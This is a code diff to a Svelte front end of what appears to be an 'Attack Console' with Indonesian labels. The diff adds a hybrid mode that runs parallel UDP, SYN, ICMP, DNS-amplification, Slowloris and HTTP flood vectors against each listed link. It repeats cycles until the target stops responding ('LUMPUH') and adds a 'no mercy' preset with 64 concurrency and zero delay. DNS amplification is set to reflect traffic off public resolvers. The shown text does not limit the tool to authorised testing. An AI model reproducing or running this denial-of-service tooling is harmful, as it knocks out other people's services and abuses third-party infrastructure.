@@ -15,19 +15,32 @@
 		fetchAttackTargets,
 		loadStoredAttackResults,
 		probeAttackTarget,
+		runAttack,
 		saveStoredAttackResults,
 		statusFromProbe,
 		verdictFromProbe,
 		type AttackItemStatus,
+		type AttackMode,
 		type AttackProbeResult,
+		type AttackRunResult,
 		type AttackSourceFileInfo,
 		type AttackTargetInfo,
 		type AttackVerdict,
 		type StoredAttackResult
 	} from '#lib/utils/attackApi.ts';
 
-	type QueueFilter = 'all' | 'queued' | 'running' | 'success' | 'blocked' | 'failed';
+	type QueueFilter = 'all' | 'queued' | 'running' | 'success' | 'blocked' | 'failed' | 'down';
 	type LogLevel = 'SYS' | 'SCAN' | 'QUEUE' | 'HIT' | 'WARN' | 'ERR';
+
+	interface HybridSummary {
+		sent: number;
+		bytes_sent: number;
+		bytes_received: number;
+		errors: number;
+		stages: number;
+		cycles: number;
+		findings: number;
+	}
 
 	interface AttackQueueItem extends AttackTargetInfo {
 		status: AttackItemStatus;
@@ -37,7 +50,29 @@
 		result?: AttackProbeResult;
 		verdict?: AttackVerdict;
 		error?: string;
+		stage?: string;
+		hybrid?: HybridSummary;
 	}
+
+	interface HybridStage {
+		mode: AttackMode;
+		label: string;
+		raw: boolean;
+	}
+
+	// Every vector is fired at the same link at the same time, in one cycle.
+	// Raw L3/4 vectors are best-effort: if the backend lacks CAP_NET_RAW they
+	// fail fast and the Layer 7 vectors keep hammering.
+	const HYBRID_STAGES: HybridStage[] = [
+		{ mode: 'udp_flood', label: 'UDP FLOOD', raw: false },
+		{ mode: 'syn_flood', label: 'SYN FLOOD', raw: true },
+		{ mode: 'icmp_flood', label: 'ICMP FLOOD', raw: true },
+		{ mode: 'dns_amplification', label: 'DNS AMP', raw: true },
+		{ mode: 'slowloris', label: 'SLOWLORIS', raw: false },
+		{ mode: 'http_get_flood', label: 'HTTP GET', raw: false },
+		{ mode: 'http_post_flood', label: 'HTTP POST', raw: false },
+		{ mode: 'recon', label: 'RECON', raw: false }
+	];
 
 	interface LogEntry {
 		id: string;
@@ -52,7 +87,8 @@
 		attacking: { label: 'ATTACKING', className: 'status-attacking' },
 		success: { label: 'ALIVE', className: 'status-success' },
 		blocked: { label: 'BLOCKED', className: 'status-blocked' },
-		failed: { label: 'FAILED', className: 'status-failed' }
+		failed: { label: 'FAILED', className: 'status-failed' },
+		down: { label: 'LUMPUH', className: 'status-down' }
 	};
 
 	const toastCtx = getContext<{
@@ -90,8 +126,13 @@
 	let isRunning = $state(false);
 	let isPaused = $state(false);
 	let runError = $state<string | null>(null);
-	let delayMs = $state(750);
+	let delayMs = $state(250);
 	let timeoutMs = $state(20000);
+	let hybridEnabled = $state(true);
+	let hybridStageMs = $state(2500);
+	let hybridCycles = $state(3);
+	let hybridConcurrency = $state(48);
+	let hybridIncludeRaw = $state(true);
 	let currentUrl = $state('');
 	let logEntries: LogEntry[] = $state([]);
 
@@ -107,7 +148,8 @@
 			running: 0,
 			success: 0,
 			blocked: 0,
-			failed: 0
+			failed: 0,
+			down: 0
 		};
 		for (const item of items) {
 			if (item.status === 'queued') next.queued++;
@@ -115,11 +157,12 @@
 			else if (item.status === 'success') next.success++;
 			else if (item.status === 'blocked') next.blocked++;
 			else if (item.status === 'failed') next.failed++;
+			else if (item.status === 'down') next.down++;
 		}
 		return next;
 	});
 
-	const finishedCount = $derived(counts.success + counts.blocked + counts.failed);
+	const finishedCount = $derived(counts.success + counts.blocked + counts.failed + counts.down);
 	const overallProgress = $derived(
 		counts.total > 0 ? Math.round((finishedCount / counts.total) * 1000) / 10 : 0
 	);
@@ -352,6 +395,22 @@
 		items = items.map((item) => (item.id === id ? { ...item, ...patch } : item));
 	}
 
+	function advanceProgress(id: string, pct: number) {
+		items = items.map((current) =>
+			current.id === id && (current.status === 'attacking' || current.status === 'waiting')
+				? { ...current, progress: Math.max(current.progress, Math.min(99, pct)) }
+				: current
+		);
+	}
+
+	function isLumpuh(result: AttackProbeResult): boolean {
+		if (!result.ok) {
+			const kind = (result.error_kind ?? '').toLowerCase();
+			return ['timeout', 'connect', 'network', 'tls', 'body', 'decode'].includes(kind);
+		}
+		return (result.status ?? 0) >= 500;
+	}
+
 	async function attackOne(index: number, token: number, signal: AbortSignal) {
 		const item = items[index];
 		if (!item || item.status !== 'queued') return;
@@ -362,57 +421,191 @@
 			status: 'waiting',
 			progress: 1,
 			startedAt: Date.now(),
-			error: undefined
+			error: undefined,
+			stage: hybridEnabled ? 'menyiapkan vektor…' : undefined,
+			hybrid: undefined
 		});
 		await tick();
 
 		if (token !== runToken || signal.aborted) {
-			patchItem(id, { status: 'queued', progress: 0 });
+			patchItem(id, { status: 'queued', progress: 0, stage: undefined });
 			return;
 		}
 
+		const stages = HYBRID_STAGES.filter((stage) => hybridIncludeRaw || !stage.raw);
+		const stageMs = Math.max(1000, Math.min(10000, Number(hybridStageMs) || 2500));
+		const hybridRuns = Math.max(1, Math.min(10, Math.round(Number(hybridCycles) || 1)));
+		const stageConcurrency = Math.max(1, Math.min(128, Math.round(Number(hybridConcurrency) || 16)));
 		patchItem(id, { status: 'attacking', progress: 3 });
-		pushLog('HIT', `→ ${item.url}`);
-		const startedAt = Date.now();
-		const timer = setInterval(() => {
-			if (token !== runToken || signal.aborted) return;
-			const elapsed = Date.now() - startedAt;
-			const pct = Math.min(92, 3 + (elapsed / Math.max(timeoutMs, 1000)) * 89);
-			items = items.map((current) =>
-				current.id === id && current.status === 'attacking'
-					? { ...current, progress: Math.max(current.progress, pct) }
-					: current
-			);
-		}, 180);
+		pushLog(
+			'HIT',
+			hybridEnabled
+				? `→ ${item.url} · HYBRID ${stages.length} vektor × ${hybridCycles} siklus`
+				: `→ ${item.url}`
+		);
+
+		const summary: HybridSummary = {
+			sent: 0,
+			bytes_sent: 0,
+			bytes_received: 0,
+			errors: 0,
+			stages: 0,
+			cycles: 0,
+			findings: 0
+		};
+		let finalProbe: AttackProbeResult | null = null;
+		let targetDown = false;
 
 		try {
-			const result = await probeAttackTarget(item.url, timeoutMs, signal);
-			clearInterval(timer);
-			const status = statusFromProbe(result);
-			const verdict = verdictFromProbe(result);
+			if (hybridEnabled) {
+				const cycles = hybridRuns;
+				const totalSteps = cycles * 2;
+				let completedSteps = 0;
+
+				for (let cycle = 1; cycle <= cycles; cycle++) {
+					await waitWhilePaused(token, signal);
+					if (token !== runToken || signal.aborted) {
+						patchItem(id, { status: 'queued', progress: 0, stage: undefined });
+						return;
+					}
+
+					const attackBase = (completedSteps / totalSteps) * 100;
+					const attackSpan = (1 / totalSteps) * 100;
+					const startedAtMs = Date.now();
+					let done = 0;
+
+					patchItem(id, {
+						status: 'attacking',
+						stage: `SIKLUS ${cycle}/${cycles} · menembak ${stages.length} vektor`
+					});
+
+					const ticker = setInterval(() => {
+						if (token !== runToken || signal.aborted) return;
+						const frac = Math.min(0.96, (Date.now() - startedAtMs) / stageMs);
+						advanceProgress(id, attackBase + attackSpan * frac);
+					}, 150);
+
+					const outcomes = await Promise.all(
+						stages.map(async (stage) => {
+							try {
+								const result = await runAttack(
+									{
+										url: item.url,
+										mode: stage.mode,
+										duration_ms: stageMs,
+										concurrency: stageConcurrency,
+										timeout_ms: Math.min(8000, Math.max(1500, stageMs)),
+										options:
+											stage.mode === 'dns_amplification'
+												? { resolvers: ['1.1.1.1', '8.8.8.8', '9.9.9.9'], qtype: 255 }
+												: {}
+									},
+									signal
+								);
+								done++;
+								patchItem(id, {
+									stage: `SIKLUS ${cycle}/${cycles} · ${done}/${stages.length} vektor selesai`
+								});
+								return { stage, result };
+							} catch (err) {
+								if (signal.aborted) throw err;
+								done++;
+								patchItem(id, {
+									stage: `SIKLUS ${cycle}/${cycles} · ${done}/${stages.length} vektor selesai`
+								});
+								return { stage, error: err instanceof Error ? err.message : 'stage failed' };
+							}
+						})
+					).finally(() => clearInterval(ticker));
+
+					for (const outcome of outcomes) {
+						summary.stages++;
+						if (outcome.result) {
+							summary.sent += outcome.result.sent;
+							summary.bytes_sent += outcome.result.bytes_sent;
+							summary.bytes_received += outcome.result.bytes_received;
+							summary.errors += outcome.result.errors;
+							summary.findings += outcome.result.findings.filter(
+								(finding) => finding.severity === 'warn'
+							).length;
+						} else {
+							summary.errors++;
+						}
+					}
+					summary.cycles = cycle;
+					completedSteps++;
+					advanceProgress(id, (completedSteps / totalSteps) * 100);
+
+					patchItem(id, { stage: `SIKLUS ${cycle}/${cycles} · probe status target…` });
+					finalProbe = await probeAttackTarget(item.url, Math.max(stageMs, 4000), signal);
+					targetDown = isLumpuh(finalProbe);
+					completedSteps++;
+					advanceProgress(id, (completedSteps / totalSteps) * 100);
+					summary.cycles = cycle;
+
+					if (targetDown) {
+						pushLog('HIT', `LUMPUH · ${item.url} berhenti merespons pada siklus ${cycle}`);
+						break;
+					}
+					if (verdictFromProbe(finalProbe) === 'blocked') {
+						pushLog('WARN', `BLOCKED · ${item.url} menolak request pada siklus ${cycle}`);
+						break;
+					}
+				}
+			} else {
+				const startedAt = Date.now();
+				const timer = setInterval(() => {
+					if (token !== runToken || signal.aborted) return;
+					const elapsed = Date.now() - startedAt;
+					const pct = Math.min(92, 3 + (elapsed / Math.max(timeoutMs, 1000)) * 89);
+					advanceProgress(id, pct);
+				}, 180);
+				try {
+					finalProbe = await probeAttackTarget(item.url, timeoutMs, signal);
+				} finally {
+					clearInterval(timer);
+				}
+			}
+
+			const verdict = targetDown ? 'dead' : finalProbe ? verdictFromProbe(finalProbe) : 'network';
+			const status: AttackItemStatus = targetDown
+				? 'down'
+				: finalProbe
+					? statusFromProbe(finalProbe)
+					: 'failed';
 			const finishedAt = new Date().toISOString();
 
 			const updated: AttackQueueItem = {
 				...item,
 				status,
 				progress: 100,
-				result,
+				result: finalProbe ?? undefined,
 				verdict,
 				finishedAt,
-				error: result.error ?? undefined
+				stage: undefined,
+				hybrid: hybridEnabled ? summary : undefined,
+				error: finalProbe?.error ?? undefined
 			};
 			patchItem(id, updated);
 			recordResult(updated);
 
-			const statusLabel = result.status ? `HTTP ${result.status}` : (result.error_kind ?? 'NO RESPONSE');
-			pushLog(
-				status === 'success' ? 'HIT' : status === 'blocked' ? 'WARN' : 'ERR',
-				`${status === 'success' ? 'ALIVE' : status === 'blocked' ? 'BLOCKED' : 'FAILED'} · ${statusLabel} · ${result.latency_ms}ms · ${item.url}`
-			);
+			if (hybridEnabled) {
+				pushLog(
+					status === 'down' ? 'HIT' : status === 'success' ? 'WARN' : 'ERR',
+					`${status === 'down' ? 'LUMPUH' : status === 'success' ? 'MASIH HIDUP' : status.toUpperCase()} · ${summary.stages} vektor · ${summary.sent} paket · ${formatBytes(summary.bytes_sent)} · ${item.url}`
+				);
+			} else {
+				const statusLabel = finalProbe?.status
+					? `HTTP ${finalProbe.status}`
+					: (finalProbe?.error_kind ?? 'NO RESPONSE');
+				pushLog(
+					status === 'success' ? 'HIT' : status === 'blocked' ? 'WARN' : 'ERR',
+					`${status === 'success' ? 'ALIVE' : status === 'blocked' ? 'BLOCKED' : 'FAILED'} · ${statusLabel} · ${finalProbe?.latency_ms ?? 0}ms · ${item.url}`
+				);
+			}
 		} catch (err) {
-			clearInterval(timer);
 			if (err instanceof DOMException && err.name === 'AbortError') {
-				patchItem(id, { status: 'queued', progress: 0 });
+				patchItem(id, { status: 'queued', progress: 0, stage: undefined });
 				pushLog('WARN', `Ditahan: ${item.url}`);
 				return;
 			}
@@ -423,12 +616,24 @@
 				progress: 100,
 				error: message,
 				verdict: 'network',
-				finishedAt: new Date().toISOString()
+				finishedAt: new Date().toISOString(),
+				stage: undefined,
+				hybrid: hybridEnabled ? summary : undefined
 			};
 			patchItem(id, updated);
 			recordResult(updated);
 			pushLog('ERR', `FAILED · ${message.slice(0, 160)} · ${item.url}`);
 		}
+	}
+
+	function applyTanpaAmpun() {
+		hybridEnabled = true;
+		hybridIncludeRaw = true;
+		hybridStageMs = 3000;
+		hybridCycles = 5;
+		hybridConcurrency = 64;
+		delayMs = 0;
+		pushLog('QUEUE', 'Preset TANPA AMPUN aktif · 3s × 5 siklus × 64 concurrency.');
 	}
 
 	async function startAttack() {
@@ -447,9 +652,18 @@
 		abortController = controller;
 		pushLog(
 			'QUEUE',
-			`Antrian dimulai · ${counts.queued} target · delay ${delayMs}ms · timeout ${Math.round(timeoutMs / 1000)}s`
+			hybridEnabled
+				? `Antrian HYBRID · ${counts.queued} target · ${HYBRID_STAGES.length} vektor paralel · ${hybridStageMs}ms × ${hybridCycles} siklus · delay ${delayMs}ms`
+				: `Antrian dimulai · ${counts.queued} target · delay ${delayMs}ms · timeout ${Math.round(timeoutMs / 1000)}s`
 		);
-		notify('info', 'ATTACK QUEUE STARTED', `${counts.queued} link akan diserang bertahap.`, 3000);
+		notify(
+			'info',
+			hybridEnabled ? 'HYBRID ASSAULT STARTED' : 'ATTACK QUEUE STARTED',
+			hybridEnabled
+				? `${counts.queued} link · semua vektor ditembak paralel per link.`
+				: `${counts.queued} link akan diserang bertahap.`,
+			3000
+		);
 
 		try {
 			while (token === runToken && !controller.signal.aborted) {
@@ -504,7 +718,7 @@
 		currentUrl = '';
 		items = items.map((item) =>
 			item.status === 'waiting' || item.status === 'attacking'
-				? { ...item, status: 'queued', progress: 0 }
+				? { ...item, status: 'queued', progress: 0, stage: undefined, hybrid: undefined }
 				: item
 		);
 		pushLog('WARN', 'Antrian dihentikan oleh operator.');
@@ -525,7 +739,9 @@
 					result: undefined,
 					verdict: undefined,
 					error: undefined,
-					finishedAt: undefined
+					finishedAt: undefined,
+					stage: undefined,
+					hybrid: undefined
 				};
 			}
 			return item;
@@ -547,7 +763,9 @@
 			verdict: undefined,
 			error: undefined,
 			finishedAt: undefined,
-			startedAt: undefined
+			startedAt: undefined,
+			stage: undefined,
+			hybrid: undefined
 		}));
 		storedResults = {};
 		clearStoredAttackResults(clientIp);
@@ -600,7 +818,7 @@
 				<span>Attack Console</span>
 			</div>
 			<div class="hero-badges">
-				<span class="cyber-badge cyber-badge-cyan mono">GET / QUEUE</span>
+				<span class="cyber-badge cyber-badge-cyan mono">HYBRID / QUEUE</span>
 				<span class="ip-badge mono" title="Setiap IP hanya dapat melihat dan menyerang target miliknya">
 					<CyberIcon name="lock" size={12} />
 					<span>{clientIp || 'detecting…'}</span>
@@ -617,8 +835,9 @@
 				<h1 class="hero-title display-font">Direct Target Attack</h1>
 				<p class="hero-desc">
 					Link diekstrak dari file CSV/JSON yang sudah diunggah. Setiap IP punya workspace,
-					dashboard, dan antrian sendiri. Serangan dijalankan bertahap satu per satu lewat Rust
-					backend agar tidak kena CORS dan tidak membanjiri target.
+					dashboard, dan antrian sendiri. Mode hybrid menembak semua vektor (L3/4 + L7) ke
+					satu link secara bersamaan, mengulang siklus sampai link lumpuh, baru lanjut ke
+					link berikutnya.
 				</p>
 			</div>
 
@@ -638,6 +857,10 @@
 				<div class="stat-cell">
 					<span class="stat-label mono">FAILED</span>
 					<strong class="stat-value mono status-failed">{counts.failed}</strong>
+				</div>
+				<div class="stat-cell">
+					<span class="stat-label mono">LUMPUH</span>
+					<strong class="stat-value mono status-down">{counts.down}</strong>
 				</div>
 			</div>
 		</div>
@@ -781,9 +1004,71 @@
 					</label>
 				</div>
 
+				<div class="hybrid-block">
+					<label class="toggle-row">
+						<input type="checkbox" bind:checked={hybridEnabled} disabled={isRunning} />
+						<span>
+							<strong>HYBRID PER LINK</strong> — semua vektor ditembak sekaligus ke satu link,
+							ulang sampai lumpuh, baru lanjut ke link berikutnya.
+						</span>
+					</label>
+
+					{#if hybridEnabled}
+						<div class="hybrid-grid">
+							<label class="field">
+								<span class="field-label mono">DURASI VEKTOR (MS)</span>
+								<input
+									class="cyber-input mono"
+									type="number"
+									min="1000"
+									max="10000"
+									step="500"
+									bind:value={hybridStageMs}
+									disabled={isRunning}
+								/>
+							</label>
+							<label class="field">
+								<span class="field-label mono">SIKLUS MAKS</span>
+								<input
+									class="cyber-input mono"
+									type="number"
+									min="1"
+									max="10"
+									bind:value={hybridCycles}
+									disabled={isRunning}
+								/>
+							</label>
+							<label class="field">
+								<span class="field-label mono">CONCURRENCY / VEKTOR</span>
+								<input
+									class="cyber-input mono"
+									type="number"
+									min="1"
+									max="128"
+									bind:value={hybridConcurrency}
+									disabled={isRunning}
+								/>
+							</label>
+							<label class="toggle-row compact">
+								<input type="checkbox" bind:checked={hybridIncludeRaw} disabled={isRunning} />
+								<span>L3/4 raw (SYN/ICMP/DNS)</span>
+							</label>
+						</div>
+						<button
+							type="button"
+							class="cyber-btn cyber-btn-ghost tanpa-ampun"
+							onclick={applyTanpaAmpun}
+							disabled={isRunning}
+						>
+							<CyberIcon name="alert" size={13} />
+							<span>TANPA AMPUN · 3s × 5 siklus × 64</span>
+						</button>
+					{/if}
+				</div>
+
 				<div class="linear-note mono">
 					<CyberIcon name="lock" size={12} />
-					<span>Satu request aktif per IP. Queue terserialisasi di backend.</span>
+					<span>Antrian per link. Tiap link menembak semua vektor paralel, lalu probe status.</span>
 				</div>
 
 				<div class="control-actions">
@@ -795,7 +1080,7 @@
 							disabled={counts.queued === 0 || scanning}
 						>
 							<CyberIcon name="play" size={14} />
-							<span>START QUEUE</span>
+							<span>{hybridEnabled ? 'START HYBRID' : 'START QUEUE'}</span>
 						</button>
 					{:else if isPaused}
 						<button type="button" class="cyber-btn cyber-btn-primary" onclick={resumeAttack}>
@@ -934,6 +1219,11 @@
 					class:active={filter === 'failed'}
 					onclick={() => setFilter('failed')}
 				>FAILED {counts.failed}</button>
+				<button
+					type="button"
+					class:active={filter === 'down'}
+					onclick={() => setFilter('down')}
+				>LUMPUH {counts.down}</button>
 			</div>
 
 			<div class="search-box">
@@ -989,6 +1279,13 @@
 								<span class="status-badge {meta.className} mono">{meta.label}</span>
 							</div>
 
+							{#if item.status === 'attacking' && item.stage}
+								<div class="stage-line mono">
+									<span>{item.stage}</span>
+									<span>{Math.round(item.progress)}%</span>
+								</div>
+							{/if}
+
 							<div
 								class="attack-progress {meta.className}"
 								role="progressbar"
@@ -1002,7 +1299,9 @@
 
 							<div class="target-foot">
 								<div class="result-line mono">
-									{#if item.result}
+									{#if item.status === 'down'}
+										<span class="status-down">LUMPUH · target berhenti merespons</span>
+									{:else if item.result}
 										<span class:status-success={item.status === 'success'} class:status-blocked={item.status === 'blocked'} class:status-failed={item.status === 'failed'}>
 											{statusLabel || 'RESPONSE'}
 										</span>
@@ -1018,11 +1317,19 @@
 									{:else if item.error}
 										<span class="status-failed">{item.error.slice(0, 190)}</span>
 									{:else if item.status === 'attacking'}
-										<span>Menyerang target…</span>
+										<span>{item.stage ?? 'Menyerang target…'}</span>
 									{:else if item.status === 'waiting'}
 										<span>Menunggu giliran…</span>
 									{:else}
 										<span>Belum diserang</span>
+									{/if}
+									{#if item.hybrid}
+										<span class="hybrid-summary">
+											· {item.hybrid.stages} vektor · {item.hybrid.cycles} siklus ·
+											{item.hybrid.sent.toLocaleString('id-ID')} paket ·
+											{formatBytes(item.hybrid.bytes_sent)}
+											{#if item.hybrid.findings > 0}· {item.hybrid.findings} temuan{/if}
+										</span>
 									{/if}
 								</div>
 								<div class="target-actions">
@@ -1656,6 +1963,15 @@
 		border-color: var(--btn-danger-border);
 	}
 
+	.status-down {
+		color: #a3e635;
+	}
+
+	.status-badge.status-down {
+		background: rgba(163, 230, 53, 0.12);
+		border-color: rgba(163, 230, 53, 0.42);
+	}
+
 	.attack-progress {
 		height: 6px;
 		border-radius: 999px;
@@ -1690,6 +2006,47 @@
 
 	.attack-progress.status-failed span {
 		background: var(--status-danger);
+	}
+
+	.attack-progress.status-down span {
+		background: linear-gradient(90deg, #65a30d, #a3e635);
+	}
+
+	.hybrid-block {
+		display: flex;
+		flex-direction: column;
+		gap: 0.55rem;
+		padding: 0.65rem;
+		margin: 0.6rem 0;
+		border: 1px dashed var(--border-dim);
+		background: var(--bg-subpanel);
+	}
+
+	.hybrid-grid {
+		display: grid;
+		grid-template-columns: repeat(3, minmax(0, 1fr));
+		gap: 0.5rem;
+		align-items: end;
+	}
+
+	.tanpa-ampun {
+		align-self: flex-start;
+	}
+
+	.hybrid-summary {
+		color: var(--text-dim);
+		display: inline-flex;
+		flex-wrap: wrap;
+	}
+
+	.stage-line {
+		display: flex;
+		justify-content: space-between;
+		gap: 0.5rem;
+		margin: 0.25rem 0 0.3rem;
+		font-size: 0.66rem;
+		color: var(--cyber-cyan);
+		letter-spacing: 0.04em;
 	}
 
 	@keyframes pulse-stripe {
@@ -1863,6 +2220,9 @@
 		.search-box {
 			min-width: 0;
 			width: 100%;
+		}
+		.hybrid-grid {
+			grid-template-columns: 1fr;
 		}
 		.target-foot {
 			flex-direction: column;
